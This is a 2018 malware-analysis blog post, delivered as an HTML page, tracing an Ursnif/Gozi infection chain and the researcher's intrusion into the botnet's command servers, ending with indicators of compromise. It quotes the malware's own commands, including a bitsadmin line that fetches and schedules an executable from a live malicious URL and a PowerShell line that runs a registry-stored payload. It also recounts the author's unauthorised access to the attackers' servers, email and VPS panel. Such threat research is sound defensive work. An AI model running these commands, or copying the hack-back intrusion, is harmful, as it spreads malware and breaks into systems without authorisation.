@@ -1,0 +1,375 @@
+<!DOCTYPE html><html lang="en"> <head><!-- Google tag (gtag.js) — Permanent Analytics Tag --><script async src="https://www.googletagmanager.com/gtag/js?id=G-R4V3Z8C24E"></script><script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+      gtag('config', 'G-R4V3Z8C24E');
+    </script><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy — Marco Ramilli, Ph.D.</title><link rel="icon" type="image/svg+xml" href="/favicon.svg"><meta name="description" content="Today I'd like to share a full path analysis including a KickBack attack which took me to gain full access to an entire Ursniff/Gozi BotNet . In other words: from a simple &#34;Malware Sample&#34; to &#34;Pwn the Attacker Infrastructure&#34;. NB: Federal Police has already been…"><meta name="author" content="Marco Ramilli, Ph.D."><link rel="canonical" href="https://marcoramilli.com/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy"><meta property="og:site_name" content="Marco Ramilli — The Living Codex"><meta property="og:type" content="article"><meta property="og:title" content="Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy — Marco Ramilli, Ph.D."><meta property="og:description" content="Today I'd like to share a full path analysis including a KickBack attack which took me to gain full access to an entire Ursniff/Gozi BotNet . In other words: from a simple &#34;Malware Sample&#34; to &#34;Pwn the Attacker Infrastructure&#34;. NB: Federal Police has already been…"><meta property="og:url" content="https://marcoramilli.com/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy"><meta property="og:image" content="https://marcoramilli.com/wp-content/uploads/2024/03/224d6-screen2bshot2b2018-08-262bat2b18-56-40-1.png"><meta name="twitter:card" content="summary_large_image"><meta name="twitter:creator" content="@Marco_Ramilli"><meta name="twitter:title" content="Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy — Marco Ramilli, Ph.D."><meta name="twitter:description" content="Today I'd like to share a full path analysis including a KickBack attack which took me to gain full access to an entire Ursniff/Gozi BotNet . In other words: from a simple &#34;Malware Sample&#34; to &#34;Pwn the Attacker Infrastructure&#34;. NB: Federal Police has already been…"><link rel="alternate" type="application/rss+xml" title="Marco Ramilli — Essays & Monographs" href="/rss.xml"><link rel="alternate" type="text/plain" title="Marco Ramilli — LLM Citation Index" href="/llms.txt"><script type="application/ld+json">{"@context":"https://schema.org","@type":"Person","@id":"https://marcoramilli.com/#person","name":"Marco Ramilli","honorificSuffix":"Ph.D.","url":"https://marcoramilli.com","jobTitle":"Founder & Deepfake Forensics / Cybersecurity Researcher","worksFor":{"@type":"Organization","name":"identifAI","url":"https://identifai.net"},"alumniOf":[{"@type":"CollegeOrUniversity","name":"University of Bologna"},{"@type":"CollegeOrUniversity","name":"University of California, Davis"}],"knowsAbout":["Face Swapping Forensics","Deepfake Detection","AI-Generated Image Fraud","De-Generative AI","Digital Content Provenance","Malware Reverse Engineering","Cyber Threat Intelligence"],"sameAs":["https://scholar.google.com/citations?user=ZXGBsdgAAAAJ&hl=en","https://dblp.org/pid/09/2177","https://www.linkedin.com/in/marcoramilli","https://x.com/Marco_Ramilli","https://github.com/marcoramilli","https://www.ted.com/speakers/marco_ramilli","https://identifai.net"]}</script> <meta name="citation_title" content="Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy"> <meta name="citation_author" content="Marco Ramilli"> <meta name="citation_author_institution" content="identifAI"> <meta name="citation_publication_date" content="2018/08/31"> <meta name="citation_online_date" content="2018/08/31"> <meta name="citation_fulltext_html_url" content="https://marcoramilli.com/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy"> <meta name="citation_language" content="en"> <meta property="article:published_time" content="2018-08-31T08:00:00Z"> <meta property="article:author" content="https://marcoramilli.com/#person"> <meta property="article:section" content="Philosophy &#38; Ethics"> <script type="application/ld+json">{"@context":"https://schema.org","@type":["TechArticle","ScholarlyArticle"],"@id":"https://marcoramilli.com/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy#article","headline":"Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy","description":"Today I'd like to share a full path analysis including a KickBack attack which took me to gain full access to an entire Ursniff/Gozi BotNet . In other words: from a simple \"Malware Sample\" to \"Pwn the Attacker Infrastructure\". NB: Federal Police has already been…","url":"https://marcoramilli.com/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy","mainEntityOfPage":"https://marcoramilli.com/essays/hacking-the-hacker-stopping-a-big-botnet-targeting-usa-canada-and-italy","datePublished":"2018-08-31","dateModified":"2018-08-31","inLanguage":"en","wordCount":2079,"image":"https://marcoramilli.com/wp-content/uploads/2024/03/224d6-screen2bshot2b2018-08-262bat2b18-56-40-1.png","articleSection":"Philosophy & Ethics","keywords":"Philosophy & Ethics, Marco Ramilli, identifAI, Cybersecurity, AI Forensics","author":{"@type":"Person","@id":"https://marcoramilli.com/#person","name":"Marco Ramilli","honorificSuffix":"Ph.D.","url":"https://marcoramilli.com"},"publisher":{"@type":"Person","@id":"https://marcoramilli.com/#person","name":"Marco Ramilli"}}</script> <link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;1,6..72,400&family=Source+Serif+4:ital,opsz,wght@0,8..60,400;0,8..60,500;1,8..60,400&display=swap" rel="stylesheet"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css" crossorigin="anonymous"><link rel="stylesheet" href="/_astro/about.BEdoWkG7.css"></head> <body> <div class="wrap"> <header class="codex-top"> <div class="codex-brand"> <a href="/" class="brand-lockup"> <span class="brand-spark" aria-hidden="true">✦</span> <span class="brand-title">MARCO RAMILLI</span> </a> <span class="brand-sub">Ph.D. · Entrepreneur, Essays &amp; Research</span> </div> <nav class="codex-nav" aria-label="Primary"> <a href="/essays" class="nav-pill active">Essays</a> <a href="/notes" class="nav-pill ">Notes</a> <a href="/talks" class="nav-pill ">Talks</a> <a href="/papers" class="nav-pill ">Papers</a> <a href="/ventures" class="nav-pill ">Ventures</a> <a href="/mentions" class="nav-pill ">Mentions</a> <a href="/about" class="nav-pill ">About</a> <button type="button" class="search-trigger" id="open-search-btn" title="Search Codex (⌘K)">
+Search ⌘K
+</button> </nav> </header> <div class="sub-ledger"> <span>
+CORPUS: 766 ARTICLES (2007–2026) ·  <a href="/notes">3 TECHNICAL NOTES</a> · <a href="/talks">62 TALKS &amp; MEDIA</a> ·  37 ACADEMIC PAPERS · 361,400 WORDS ·  <a href="/mentions">1,067 PRESS CITATIONS</a>   </span> <span>
+SYNDICATION: <a href="/rss.xml">RSS</a> ·  <a href="https://www.linkedin.com/in/marcoramilli" target="_blank" rel="noopener">
+LINKEDIN (<span id="top-li-followers">20.1K</span>)
+</a> 
+·  <a href="https://x.com/Marco_Ramilli" target="_blank" rel="noopener">
+X (<span id="top-x-followers">4.43K</span>)
+</a> </span> </div> <div class="codex-grid"> <aside class="dir-col" data-pagefind-ignore> <figure class="portrait-plate"> <a href="/"> <img src="/assets/frontispiece.jpg" alt="Marco Ramilli Portrait"> </a> <figcaption class="plate-caption"> <strong>FIG. 01 · M. RAMILLI</strong> <span>CESENA · LONDON</span> </figcaption> </figure> <div class="dir-heading">I. Built &amp; Backed</div> <ul class="dir-list"> <li><a href="/ventures#identifai">identifAI</a><span>2024–</span></li> <li><a href="/ventures#digwise">Digwise Capital</a><span>VC</span></li> <li><a href="/ventures#palantir">Palantir Tech.</a><span>PLTR</span></li> <li><a href="/ventures#yoroi">Yoroi (→ Tinexta)</a><span>2015–24</span></li> <li><a href="/ventures#simplenetworks">SimpleNetworks</a><span>2009–26</span></li> </ul> <div class="dir-heading">II. Open &amp; Empirical</div> <ul class="dir-list"> <li><a href="/papers/quantifying-the-ai-technical-debt">SynthScan Data</a><span>Open</span></li> <li> <a href="/slopcodemonitor" style>
+SlopCodeMonitor
+</a> <span>Live</span> </li> <li> <a href="/vc-telemetry" style>
+VC Telemetry
+</a> <span>Live</span> </li> </ul> <div class="dir-heading"> <a href="/books" style="color: inherit;">
+III. Published Books
+</a> </div> <ul class="dir-list" style> <li> <a href="/books#security-testing-methodology" style>
+Security Testing
+</a> <span>2012</span> </li> <li> <a href="/books#electronic-voting-systems" style>
+Electronic Voting
+</a> <span>2010</span> </li> </ul>  <div class="dir-heading">IV. Codex Taxonomy</div> <ul class="dir-list" style="margin-bottom: 0;"> <li> <a href="/essays?cat=ai-provenance">AI &amp; Provenance</a> <span>41</span> </li><li> <a href="/essays?cat=cyber-defense">Cyber Defense</a> <span>476</span> </li><li> <a href="/essays?cat=malware-apt">Malware &amp; APTs</a> <span>226</span> </li><li> <a href="/essays?cat=philosophy">Philosophy &amp; Ethics</a> <span>18</span> </li><li> <a href="/essays?cat=venture">Venture &amp; Company Building</a> <span>8</span> </li> <li> <a href="/notes">Technical Notes</a> <span>3</span> </li> <li> <a href="/talks">Talks &amp; Media</a> <span>62</span> </li> <li> <a href="/papers">Academic Papers</a> <span>37</span> </li> <li> <a href="/books">Published Books</a> <span>2</span> </li> <li> <a href="/mentions">Press &amp; Mentions</a> <span>1067</span> </li> <li> <a href="/essays">Full Chronology</a> <span>766</span> </li>  </ul>  </aside> <main data-pagefind-body>   <article> <header style="border-bottom: 1px solid var(--rule); padding-bottom: 22px; margin-bottom: 28px;"> <div class="mono-meta">  <span>2018-08-31</span> <span>· PHILOSOPHY &amp; ETHICS</span>  <span>· 2,079 WORDS (10 MIN READ)</span> </div> <h1 style="font-size: 34px; font-weight: 600; line-height: 1.18; margin-bottom: 10px;"> Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy </h1>  </header> <figure style="border: 1px solid var(--rule); padding: 6px; background: #FFFFFF; margin-bottom: 26px; max-width: 68ch;"> <img src="https://marcoramilli.com/wp-content/uploads/2024/03/224d6-screen2bshot2b2018-08-262bat2b18-56-40-1.png" alt="Hacking The Hacker. Stopping a big botnet targeting USA, Canada and Italy" loading="eager" decoding="async" onerror="this.closest('figure').style.display='none'" style="width: 100%; max-height: 410px; object-fit: contain; display: block; background: var(--box);"> </figure> <div class="prose"><p>Today I&#39;d like to share a full path analysis including a KickBack attack which took me to gain full access to an entire Ursniff/Gozi BotNet .</p>
+<p>In other words:  from a simple &quot;Malware Sample&quot; to &quot;Pwn the Attacker Infrastructure&quot;.</p>
+<p><strong>NB: Federal Police has already been alerted on such a topic as well as National and International CERTs/CSIRT (on August 26/27 2018) . Attacked companies and compromised hosts should be already reached out. If you have no idea about this topic until now it means, with high probability, you/your company is not involved on that threat. I am not going to public disclose the victims IPs.</strong></p>
+<p><strong>This disclosure follows the ethical disclosure procedure, which it is close to responsible disclosure procedure but mainly focused on incident rather than on vulnerabilities.</strong></p>
+<p>Since blogging is not my business, I do write on my personal blog to share knowledge on Cyber Security, I will describe some of the main steps that took me to own the attacker infrastructure. I will no disclose the found Malware code nor the Malware Command and Control code nor details on attacker&#39;s group, since I wont put on future attackers new Malware source code ready to be used.</p>
+<p>My entire &quot;Cyber adventure&quot; began from a simple email within a .ZIP file named &quot;Nuovo Documento1.zip&quot; as an apparently normal attachment (sha256: 79005f3a6aeb96fec7f3f9e812e1f199202e813c82d254b8cc3f621ea1372041) . Inside the ZIP a .VBS file (sha265: 42a7b1ecb39db95a9df1fc8a57e7b16a5ae88659e57b92904ac1fe7cc81acc0d) which for the time being August 21 2018 was totally unknown from VirusTotal (unknown = not yet analysed) was ready to get started through double click. The VisualBasic Script (Stage1) was heavily obfuscated in order to avoid simple reverse engineering analyses on it, but I do like  de-obfuscate hidden code (every time it&#39;s like a personal challenge). After some hardworking-minutes ( 😀 ) Stage1 was totally de-obfuscated and ready to be interpreted in plain text. It appeared clear to me that Stage1 was in charged of evading three main AVs such as: Kaspersky Lab, Panda Security and Trend Micro by running simple scans on Microsoft Regedit and dropping and executing additional software.</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/224d6-screen2bshot2b2018-08-262bat2b18-56-40.png" alt=""></p>
+<p>Stage1. Obfuscation</p>
+<p>Indeed if none of searched AV were found on the target system Stage1 was acting as a simple downloader. The specific performed actions follows:</p>
+<blockquote>
+<p>&quot;C:WindowsSystem32cmd.exe&quot; /c bitsadmin /transfer msd5 /priority foreground <a href="https://englandlistings.com/pagverd75.php">https://englandlistings.com/pagverd75.php</a> C:UsersJ8913<del>1.SEAAppDataLocalTemp/rEOuvWkRP.exe &amp;schtasks /create /st 01:36 /sc once /tn srx3 /tr C:UsersJ8913</del>1.SEAAppDataLocalTemp/rEOuvWkRP.exe</p>
+</blockquote>
+<p>Stage1 was dropping and executing a brand new PE file named: rEOuvWkRP.exe (sha256: 92f59c431fbf79bf23cff65d0c4787d0b9e223493edc51a4bbd3c88a5b30b05c) using the bitsadmin.exe native Microsoft program. BitsAdmin.exe is a command-line tool that system admin can use to create download or upload jobs and monitor their progress over time. This technique have been widely used by <a href="https://www.group-ib.com/resources/threat-research/Anunak_APT_against_financial_institutions.pdf">Anunak APT</a> during bank frauds on the past few years.</p>
+<p>The Stage2 analysis (huge step ahead here)  brought me to an additional brand new Drop and Decrypt stager. Stage3 introduced additional layers of anti-reverse engineering. The following image shows the additional PE section within high entropy on it. It&#39;s a significative indication of a Decrypter activity.</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/a48ce-screen2bshot2b2018-08-262bat2b19-33-14.png" alt=""></p>
+<p>Stage2. Drop and Decrypt the Stage3. You might appreciate the high Entropy on added section</p>
+<p>Indeed Stage 3 (sha256: 84f3a18c5a0dd9af884293a1260dce1b88fc0b743202258ca1097d14a3c9d08e) was packed as well. A UPX algorithm was used to hide the real payload in such a way many AV engines were not able to detect it since signature was changing from original payload. Finally the de-packed payload presented many interesting features; for example it was weaponised with evasion techniques such as: <strong>timing</strong> delay (through <strong>sleep</strong>), <strong>loop</strong> <strong>delay</strong> by calling 9979141 times <strong>GetSystemTimeAsFileTime</strong> API, <strong>BIOS</strong> <strong>versioning</strong> harvesting, <strong>system</strong> <strong>manufacturer</strong> <strong>information</strong> and <strong>system</strong> <strong>fingerprinting</strong> to check if it was running on virtual or physical environment. It installed itself on windows auto-run registry to get persistence on the victim machine. The following action was performed while running in background flag:</p>
+<blockquote>
+<p>cmd.exe /C powershell invoke-expression([System.Text.Encoding]::ASCII.GetString((get-itemproperty &#39;HKCU:SoftwareAppDataLowSoftwareMicrosoft4CA108BF-3B6C-5EF4-2540-9F72297443C6&#39;).Audibrkr))</p>
+</blockquote>
+<p>The final payload executed the following commands and spawned two main services (WSearch, WerSvc) on the target.</p>
+<blockquote>
+<blockquote>
+<p>&quot;C:UsersJ8913~1.SEAAppDataLocalTemp2e6d628189703d9ad4db9e9d164775bd.exe&quot;</p>
+</blockquote>
+<blockquote>
+<p>C:WindowssysWOW64wbemwmiprvse.exe -secured -Embedding</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Program FilesInternet Exploreriexplore.exe&quot; -Embedding</p>
+</blockquote>
+<blockquote>
+<p>C:Windowssystem32DllHost.exe /Processid:{F9717507-6651-4EDB-BFF7-AE615179BCCF}</p>
+</blockquote>
+<blockquote>
+<p>C:Windowssystem32wbemwmiprvse.exe -secured -Embedding</p>
+</blockquote>
+<blockquote>
+<p>?C:Windowssystem32wbemWMIADAP.EXE wmiadap.exe /F /T /R</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Program Files (x86)Internet ExplorerIEXPLORE.EXE&quot; SCODEF:2552 CREDAT:209921 /prefetch:2</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Program Files (x86)Internet ExplorerIEXPLORE.EXE&quot; SCODEF:2552 CREDAT:406536 /prefetch:2</p>
+</blockquote>
+<blockquote>
+<p>C:Windowssystem32rundll32.exe C:Windowssystem32inetcpl.cpl,ClearMyTracksByProcess Flags:264 WinX:0 WinY:0 IEFrame:0000000000000000</p>
+</blockquote>
+<blockquote>
+<p>C:Windowssystem32rundll32.exe C:Windowssystem32inetcpl.cpl,ClearMyTracksByProcess Flags:65800 WinX:0 WinY:0 IEFrame:0000000000000000</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Program Files (x86)Internet ExplorerIEXPLORE.EXE&quot; SCODEF:3004 CREDAT:209921 /prefetch:2</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Program Files (x86)Internet ExplorerIEXPLORE.EXE&quot; SCODEF:3004 CREDAT:144390 /prefetch:2</p>
+</blockquote>
+<blockquote>
+<p>C:Windowssystem32SearchIndexer.exe /Embedding</p>
+</blockquote>
+<blockquote>
+<p>taskhost.exe SYSTEM</p>
+</blockquote>
+<blockquote>
+<p>C:WindowsSystem32wsqmcons.exe</p>
+</blockquote>
+<blockquote>
+<p>taskhost.exe $(Arg0)</p>
+</blockquote>
+<blockquote>
+<p>C:WindowsSystem32svchost.exe -k WerSvcGroup</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Windowssystem32SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe1_ GlobalUsGthrCtrlFltPipeMssGthrPipe1 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Windowssystem32SearchFilterHost.exe&quot; 0 552 556 564 65536 560</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:WindowssysWow64SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11082_ GlobalUsGthrCtrlFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11082 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;  &quot;1&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Windowssystem32SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11083_ GlobalUsGthrCtrlFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11083 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;  &quot;1&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:WindowssysWow64SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11084_ GlobalUsGthrCtrlFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11084 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;  &quot;1&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Windowssystem32SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe5_ GlobalUsGthrCtrlFltPipeMssGthrPipe5 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:WindowssysWow64SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11086_ GlobalUsGthrCtrlFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11086 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;  &quot;1&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Windowssystem32SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11087_ GlobalUsGthrCtrlFltPipeMssGthrPipe_S-1-5-21-3908037912-2838204505-3570244140-11087 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;  &quot;1&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Windowssystem32SearchProtocolHost.exe&quot; GlobalUsGthrFltPipeMssGthrPipe8_ GlobalUsGthrCtrlFltPipeMssGthrPipe8 1 -2147483646 &quot;SoftwareMicrosoftWindows Search&quot; &quot;Mozilla/4.0 (compatible; MSIE 6.0; Windows NT; MS Search 4.0 Robot)&quot; &quot;C:ProgramDataMicrosoftSearchDataTempusgthrsvc&quot; &quot;DownLevelDaemon&quot;</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Program Files (x86)Internet ExplorerIEXPLORE.EXE&quot; SCODEF:592 CREDAT:209921 /prefetch:2</p>
+</blockquote>
+<blockquote>
+<p>cmd /C &quot;nslookup myip.opendns.com resolver1.opendns.com &gt; C:UsersJ8913~1.SEAAppDataLocalTemp34B0.bi1&quot;</p>
+</blockquote>
+<blockquote>
+<p>cmd /C &quot;echo -------- &gt;&gt; C:UsersJ8913~1.SEAAppDataLocalTemp34B0.bi1&quot;</p>
+</blockquote>
+<blockquote>
+<p>C:Windowssystem32schtasks.exe /delete /f /TN &quot;MicrosoftWindowsCustomer Experience Improvement ProgramUploader&quot;</p>
+</blockquote>
+<blockquote>
+<p>C:Windowssystem32WerFault.exe -u -p 2524 -s 288</p>
+</blockquote>
+<blockquote>
+<p>&quot;C:Windowssystem32wermgr.exe&quot; &quot;-queuereporting_svc&quot; &quot;C:ProgramDataMicrosoftWindowsWERReportQueueAppCrash_taskhost.exe_82b9a110b3b94c55171865162b471ffb8fadc7c6_cab_0ab86b12&quot;</p>
+</blockquote>
+<blockquote>
+<p>nslookup  myip.opendns.com resolver1.opendns.com</p>
+</blockquote>
+</blockquote>
+<p>Stage3 finally connects back to <strong>C2s</strong> once checked its own ip address. Two main C2s were observed:</p>
+<ul>
+<li><ul>
+<li><strong>C2 level_1</strong> (for domains and ips check the IoC section). The Stage3 connects back to C2 level_1 to get weaponised. Level_1 Command and Controls get information on victims and deliver plugins to expand the infection functionalities.</li>
+<li><strong>C2 level_2</strong> (for domains and ips check the IoC section). Stage 3 indirectly connects to C2 level_2 in order to give stolen information. It &#39;s a Ursniff/Gozi and it exfiltrates user credentials by looking for specific files, getting user clipboard and by performing main in the browser attack against main web sites such as: paypal gmail, microsoft and many online services.</li>
+</ul>
+</li>
+</ul>
+<p>So far so good. Everything looks like one of my usual analyses, but something got my attention. The <strong>C2 level_1</strong> had an administration panel which, on my personal point of view, was &quot;hand made&quot; and pretty &quot;young&quot; as implementation by meaning of HTML with not client side controls, no clickjacking controls and not special login tokens. According to Yoroi&#39;s mission (to defend its customers) I decided to go further and try to defend people and/or infected companies by getting inside the entire network and  to collaborate to local authorities to shut them down, by getting as much information as possible in order to help federal and local police to fight the Cyber Crime.</p>
+<p>Fortunately I spotted a file inclusion vulnerability in Command and Control which took me in ! The following image shows a reverse shell I spawned on Attacker&#39;s command and control.</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/e4d65-screen2bshot2b2018-08-262bat2b21-46-54.png" alt=""></p>
+<p>Reverse Shell On C2 Stage_1</p>
+<p>Now, <strong>I was able to download the entire Command and Control Source Code (php)</strong> and study it ! The study of this brand new C2  took me to the next level. First of all I was able to get access to the local database where I found a lot of infected IPs (the IPs which were communicating back to C2 level_1). The following image proves that the downloaded Command and Control system has Macedonian dialect (Cyrillic language) on it, according to Anunak APT report made by group-ib.</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/b8d58-screen2bshot2b2018-08-262bat2b21-51-10.png" alt=""></p>
+<p>Command and Control Source Code (snip)</p>
+<p>The following image represents a simple screenshot of the database dump within Victim IPs (which are undisclosed for privacy reasons).</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/198d1-screen2bshot2b2018-08-262bat2b21-52-57.png" alt=""></p>
+<p>C2 level_1 Database</p>
+<p>Additional investigations on database brought new connected IPs. Those IPs were querying the MySQL with administrative rights. At least additional two layers of C2 were present. While the level_1 was weaponising the malware implant the level_2 was collecting information from victims. Thanks to the source code study has been possibile to found more 0Days to be used against C2 and in order to break into the C2 level_2 . Now I was able to see encrypted URLs coming from infected hosts.  Important steps ahead are intentionally missing. Among many URLs the analyst was able to figure out a &quot;test&quot; connection from the Attacker and focus to decrypt such a connection. Fortunately everything needed was written on command and control source code. In the specific case the following function was fundamental to get to clear text !</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/3fade-preparationbeforedecryption.png" alt=""></p>
+<p>URL Decryption Function</p>
+<p>The eKey was straight on the DB and the decryption function was quite easy to reverse. Finally it was possible to figured out how to decrypt the attacker testing string (the first transaction available on logs) and voilà, it was possible to checkin in attacker&#39;s email 😀 !</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/1efc4-foundemailvpspassword.png" alt=""></p>
+<p>Attacker eMail: VPS credentials</p>
+<p>Once &quot;in&quot; a new need came: discovering the entire network by getting access to the VPS control panel. After some active steps directly on the attacker infrastructure it was possible to get access to the entire VPS control panel. At this point it was clear the general infrastructure picture* and how to block the threat, not only for customers but for everybody !</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/96f91-screen2bshot2b2018-08-272bat2b15-28-13.png" alt=""></p>
+<p>Attacker VPS Environment</p>
+<p>Sharing these results for free would make vendors (for example: AV companies, Firewall companies, IDS companies and son on) able to update their signatures and to block such a threat for everybody all around the world. I am sure that this work would not block malicious actors, BUT at least we might rise our voice against cyber criminals !</p>
+<p><strong>Summary:</strong></p>
+<p>In this post I described the main steps that took me to gain access to a big Ursniff/Gozi Botnet in order <strong>to shut it down by alerting federal and national authorities</strong> (no direct destructive actions have been performed on attacker infrastructure). The threat appeared very well structured, Docker containers were adopted in order to automatise the malicious infrastructure deployment and the code was quite well engineered. Many layers of command and control were found and the entire infrastructure was probably set up from a criminal organisation and not from a single person.</p>
+<p>The following graph shows the victim distribution on August 2018. <strong>The main targets currently are USA with a 47% of the victims, followed by Canada (29.3%) and Italy (7.3%)</strong>. Total victims on August 2018 are several thousands.</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/8bec3-screenshot_2018-08-27_122240.png" alt=""></p>
+<p>Victims Distribution on August 24 2018</p>
+<p>During the analyses was interesting to observe attacker was acquiring domains from an apparent &quot;black market&quot;where many actors where selling and buying &quot;apparent compromised domains&quot; (no evidence on this last sentence, only feeling). The system (following picture) looks like a trading platform within public API that third party systems can operate such as stock operators.</p>
+<p><img loading="lazy" decoding="async" onerror="this.style.display='none'" src="https://marcoramilli.com/wp-content/uploads/2024/03/28448-screen2bshot2b2018-08-282bat2b10-42-30.png" alt=""></p>
+<p>Apparent Domain BlackMarket</p>
+<p>Hope you enjoyed the reading.</p>
+<p><strong>IoCs</strong>:</p>
+<p>Following a list of interesting artefacts that would be helpful to block and prevent the described threat.</p>
+<p><strong>Hashes</strong>:</p>
+<ul>
+<li>42a7b1ecb39db95a9df1fc8a57e7b16a5ae88659e57b92904ac1fe7cc81acc0d (.vbs)</li>
+<li>79005f3a6aeb96fec7f3f9e812e1f199202e813c82d254b8cc3f621ea1372041 (Nuovo Documento1.zip)</li>
+<li>92f59c431fbf79bf23cff65d0c4787d0b9e223493edc51a4bbd3c88a5b30b05c (rEOuvWkRP.exe)</li>
+<li>84f3a18c5a0dd9af884293a1260dce1b88fc0b743202258ca1097d14a3c9d08e (Stage 3.exe)</li>
+</ul>
+<p><strong>Windows Services Names</strong>:</p>
+<ul>
+<li>WSearch</li>
+<li>WerSvc</li>
+</ul>
+<p><strong>Involved eMails</strong>:</p>
+<ul>
+<li><a href="mailto:890808977777@mail.ru">890808977777@mail.ru</a></li>
+<li><a href="mailto:willi12s@post.com">willi12s@post.com</a></li>
+</ul>
+<p><strong>Involved IPs</strong>:</p>
+<ul>
+<li>198[.]54[.]116[.]126 (Dropper Stage 2)</li>
+<li>195[.]123[.]237[.]123 (C2 level_1)</li>
+<li>185[.]212[.]47[.]9 (C2 level_1)</li>
+<li>52[.]151[.]62[.]5 (C2 level_1)</li>
+<li>185[.]154[.]53[.]185 (C2 level_1)</li>
